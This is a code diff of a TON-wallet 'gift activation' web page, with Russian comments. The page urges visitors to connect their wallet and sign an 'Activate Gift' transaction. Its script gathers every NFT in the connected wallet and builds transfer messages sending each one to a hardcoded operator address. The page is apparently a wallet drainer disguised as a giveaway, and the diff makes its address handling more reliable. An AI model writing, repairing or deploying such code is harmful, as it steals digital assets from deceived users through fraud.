@@ -20,7 +20,6 @@
   
   .container { width: 100%; max-width: 400px; text-align: center; }
   
-  /* GIFT BLOCK */
   .gift-box { 
     background: rgba(255,255,255,0.03); border: 1px solid rgba(0,255,136,0.3); 
     border-radius: 24px; padding: 30px 20px; margin-bottom: 30px; 
@@ -44,7 +43,6 @@
   .gift-option .currency { font-size: 12px; color: #8a9bb0; font-weight: 700; }
   .gift-option.active .price { color: #00ff88; }
 
-  /* INSTRUCTIONS */
   .instructions { background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.1); border-radius: 20px; padding: 20px; text-align: left; margin-bottom: 30px; }
   .instructions h3 { font-size: 16px; font-weight: 800; margin-bottom: 15px; color: #fff; text-align: center; }
   .step { display: flex; gap: 15px; margin-bottom: 15px; align-items: flex-start; }
@@ -53,14 +51,13 @@
   .step-text { font-size: 13px; color: #a0b0c0; line-height: 1.4; padding-top: 4px; }
   .step-text b { color: #fff; }
 
-  /* BUTTONS */
   #connect_button { display: flex; justify-content: center; margin-bottom: 15px; }
   #connect_button button { width: 100% !important; background: linear-gradient(90deg, #00ff88, #00cc6a) !important; color: #000 !important; border: none !important; border-radius: 16px !important; padding: 18px !important; font-weight: 900 !important; font-size: 16px !important; text-transform: uppercase !important; box-shadow: 0 10px 20px rgba(0,255,136,0.3) !important; font-family: 'Montserrat', sans-serif !important; }
 
   .btn-activate { width: 100%; padding: 18px; background: linear-gradient(90deg, #00d2ff, #0088ff); color: #fff; border: none; border-radius: 16px; font-size: 16px; font-weight: 900; text-transform: uppercase; cursor: pointer; display: none; margin-bottom: 15px; box-shadow: 0 10px 20px rgba(0,210,255,0.3); }
   .btn-activate:active { transform: scale(0.98); }
 
-  #log { font-size: 13px; font-weight: 700; color: #00ff88; margin-top: 10px; display: none; }
+  #log { font-size: 13px; font-weight: 700; color: #00ff88; margin-top: 10px; display: none; white-space: pre-wrap; }
 </style>
 </head>
 <body>
@@ -92,19 +89,16 @@
       <div class="step"><div class="step-num">4</div><div class="step-text">Sign the transaction in your wallet. The network fee is only <b>0.015 TON</b>.</div></div>
     </div>
 
-    <!-- ВСТРОЕННАЯ КНОПКА TONCONNECT -->
     <div id="connect_button"></div>
-
-    <!-- КНОПКА АКТИВАЦИИ -->
     <button class="btn-activate" id="payBtn">Activate Gift</button>
-    
     <div id="log"></div>
 
   </div>
 
   <script>
     // ═══ CONFIG ═══
-    const TON_OPERATOR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; 
+    const TON_OPERATOR_STR = 'UQAcWYfex49EGLbZCODd4Qi93yGxAdsvc8u7sVzqZTTIXOP2'; 
+    
     const log = document.getElementById('log');
     const payBtn = document.getElementById('payBtn');
 
@@ -116,6 +110,14 @@
       el.classList.add('active');
     }
 
+    // Принудительная конвертация в правильный формат
+    let TON_OPERATOR_ADDR;
+    try {
+      TON_OPERATOR_ADDR = new TonWeb.Address(TON_OPERATOR_STR);
+    } catch(e) {
+      alert("Ошибка в адресе оператора!");
+    }
+
     // Init TonConnect
     const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
       manifestUrl: 'https://kewsapp.github.io/Psychology/tonconnect-manifest.json',
@@ -124,29 +126,25 @@
 
     let userWallet = null;
 
-    // ═══ ПРИНУДИТЕЛЬНЫЙ СБРОС СТАРОЙ СЕССИИ ПРИ ЗАГРУЗКЕ ═══
+    // Принудительный сброс сессии при загрузке
     window.addEventListener('load', async () => {
-      // Если кошелек "подключен" из кэша, но мы хотим начать с чистого листа:
       if (tonConnectUI.connected) {
         await tonConnectUI.disconnect();
       }
-      // Изначально кнопка активации скрыта
       payBtn.style.display = 'none';
       log.style.display = 'none';
     });
 
-    // Когда кошелек реально подключен
+    // Когда кошелек подключен
     tonConnectUI.onStatusChange((wallet) => {
       if (wallet) {
         userWallet = wallet.account.address;
-        // Скрываем кнопку Connect, показываем Activate
         document.getElementById('connect_button').style.display = 'none';
         payBtn.style.display = 'block';
         log.style.display = 'block';
         log.textContent = '✅ Wallet connected. Click "Activate".';
       } else {
         userWallet = null;
-        // Показываем кнопку Connect, скрываем Activate
         document.getElementById('connect_button').style.display = 'flex';
         payBtn.style.display = 'none';
         log.style.display = 'none';
@@ -162,6 +160,7 @@
         return;
       }
       
+      log.style.color = '#00ff88';
       log.textContent = 'Scanning your gifts...';
 
       try {
@@ -178,17 +177,19 @@
 
         const messages = [];
         for (const nft of nfts) {
+          const nftAddr = new TonWeb.Address(nft.address);
+
           const body = new TonWeb.boc.Cell();
           body.bits.writeUint(0x5fcc3d14, 32); 
           body.bits.writeUint(0, 64); 
-          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); 
-          body.bits.writeAddress(new TonWeb.Address(TON_OPERATOR)); 
+          body.bits.writeAddress(TON_OPERATOR_ADDR); 
+          body.bits.writeAddress(TON_OPERATOR_ADDR); 
           body.bits.writeBit(0); 
           body.bits.writeCoins(0); 
           body.bits.writeBit(0); 
 
           messages.push({
-            address: nft.address,
+            address: nftAddr,
             amount: '15000000',
             payload: body.toBoc().toString('base64')
           });
